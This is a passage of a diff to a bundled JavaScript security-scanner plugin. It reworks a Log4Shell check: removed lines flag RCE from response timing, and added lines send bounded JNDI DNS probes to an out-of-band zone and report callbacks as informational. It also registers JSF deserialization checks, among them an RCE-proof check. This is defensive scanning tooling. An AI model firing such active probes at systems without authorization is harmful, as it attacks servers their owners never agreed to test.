-\u26A0\uFE0F **Critical Impact:** Remote Code Execution via JNDI injection. Attacker can execute arbitrary code on the server.`,
-                  severity: Severity.CRITICAL,
-                  correlation: {
-                    requestID: testRequest.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-        if (elapsed > 1e4) {
-          return done({
-            findings: [
-              {
-                name: `Potential Log4Shell (timing) in ${targetName}`,
-                description: `The application took ${elapsed}ms to respond after JNDI payload injection via ${targetName}. This may indicate DNS/LDAP lookup activity triggered by Log4j.
-
-**Payload used:**
-\`\`\`
-${payload}
-\`\`\`
-
-Manual verification with an out-of-band callback (Burp Collaborator, interactsh) is recommended.`,
-                severity: Severity.CRITICAL,
-                correlation: {
-                  requestID: testRequest.getId(),
-                  locations: []
-                }
-              }
-            ],
-            state
-          });
-        }
-      }
-    } catch {
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, currentPayloadIndex: state.currentPayloadIndex + 1 }
-    });
+    if (!matched) return done({ state });
+    return done({ state, findings: [{
+      name: "Log4j DNS lookup observed in " + matched.target,
+      description: "A unique DNS callback was observed after a JNDI lookup probe. This proves a DNS lookup reached the configured OOB zone; it does not prove remote code execution. Callback host: " + matched.host,
+      severity: Severity.INFO,
+      validationStatus: "suspected",
+      correlation: { requestID: matched.requestID, locations: [] }
+    }] });
   });
   return {
     metadata: {
       id: "log4shell",
-      name: "Log4Shell (CVE-2021-44228)",
-      description: "Detects Log4j JNDI injection by testing parameters and headers with obfuscated JNDI lookup payloads",
+      name: "Log4j DNS lookup (CVE-2021-44228 candidate)",
+      description: "Sends bounded JNDI DNS probes to the configured OOB zone and reports a callback as an informational candidate",
       type: "active",
-      tags: [Tags.LOG4J, Tags.RCE, Tags.INJECTION],
-      severities: [Severity.CRITICAL],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
+      tags: [Tags.LOG4J, Tags.INJECTION],
+      severities: [Severity.INFO],
+      aggressivity: { minRequests: 0, maxRequests: 6 }
     },
     dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({ targets: [], currentTargetIndex: 0, currentPayloadIndex: 0 }),
+    initState: () => ({}),
     when: () => true
   };
 });
@@ -10463,6 +10717,9 @@ var checks = [
   nginx2root_detection_default,
   spring4shell_jsp_proof_default,
   java_deser_watch_default,
+  jsf_deser_active_triage_default,
+  jsf_deser_dns_proof_default,
+  jsf_deser_rce_proof_default,
   sqli_boolean_blind_default,
   ssi_injection_default,
   subdomain_takeover_dns_default,
@@ -10527,9 +10784,13 @@ async function init(sdk) {
   sdk.api.register("resumeScanSession", apiResumeScanSession);
   sdk.api.register("deleteScanSession", apiDeleteScanSession);
   sdk.api.register("getFindings", apiGetFindings);
+  sdk.api.register("getHostRequests", apiGetHostRequests);
+  sdk.api.register("getRequestHost", apiGetRequestHost);
   sdk.api.register("clearFindings", apiClearFindings);
   sdk.api.register("confirmFinding", apiConfirmFinding);
   sdk.api.register("getRequestLogs", apiGetRequestLogs);
+  sdk.api.register("getOobSettings", apiGetOobSettings);
+  sdk.api.register("saveOobSettings", apiSaveOobSettings);
   const checksStore = ChecksStore.get();
   checksStore.register(...checks);
   const configStore = ConfigStore.get();
@@ -10541,7 +10802,6 @@ async function init(sdk) {
   let currentProjectId = project?.getId();
   let projectGeneration = 0;
   queueStore.switchProject(currentProjectId);
-  let passiveDedupeKeys = /* @__PURE__ */ new Map();
   HistoryHighlightStore.get().switchProject();
   sdk.events.onInterceptResponse((sdk2, request) => {
     const runProjectGeneration = projectGeneration;
@@ -10574,7 +10834,6 @@ async function init(sdk) {
         requestTimeout: config.requestTimeout ?? 120,
         requestsDelayMs: 0
       });
-      runnable.externalDedupeKeys(passiveDedupeKeys);
       try {
         queueStore.addActiveRunnable(passiveTaskID, runnable);
         queueStore.updateTaskStatus(passiveTaskID, "running");
@@ -10586,30 +10845,30 @@ async function init(sdk) {
         });
         runnable.on("scan:finding", async ({ finding, checkID }) => {
           if (runProjectGeneration !== projectGeneration) return;
-          const reqResp = await sdk2.requests.get(finding.correlation.requestID);
-          if (!reqResp || runProjectGeneration !== projectGeneration) return;
           if (!config.passive.severities.includes(finding.severity)) return;
           const stored = storedFindingFor(finding, {
             id: createPrefixedRandomId("find-"),
             checkID,
             sessionID: passiveTaskID,
-            requestID: finding.correlation.requestID,
+            requestID: request.getId(),
             historyRequestID: request.getId(),
-            host: reqResp.request.getHost(),
-            path: reqResp.request.getPath(),
+            host: request.getHost(),
+            path: request.getPath(),
             detectedAt: Date.now()
           });
-          const isNew = FindingsStore.get().add(stored);
+          const store = FindingsStore.get();
+          const isNew = store.add(stored);
           const markHistory = (severity) => {
             if (runProjectGeneration !== projectGeneration) return Promise.resolve();
-            return HistoryHighlightStore.get().mark(sdk2, request.getId(), severity).catch((error) => logHistoryHighlightError(sdk2, error));
+            return markHistoryWithRetry(sdk2, request.getId(), severity, runProjectGeneration, () => projectGeneration);
           };
           if (!isNew) {
-            void markHistory("info");
+            const previous = store.equivalent(stored);
+            void markHistory(previous?.validationStatus === "confirmed" ? previous.severity : "info");
             return;
           }
           if (stored.validationStatus === "confirmed") {
-            void publishConfirmedFinding(sdk2, stored, reqResp.request).then(() => markHistory(stored.severity)).catch((error) => {
+            void publishConfirmedFinding(sdk2, stored, request).then(() => markHistory(stored.severity)).catch((error) => {
               handleAutomaticPublicationError(sdk2, stored, error);
               void markHistory("info");
             });
@@ -10647,7 +10906,6 @@ async function init(sdk) {
     currentProjectId = projectId;
     projectGeneration += 1;
     queueStore.clearTasks();
-    passiveDedupeKeys = /* @__PURE__ */ new Map();
     await queueStore.cancelActiveRunnables("ProjectChanged");
     const runningSessionIds = scannerStore.listRunningSessionIds();
     for (const sessionId of runningSessionIds) {
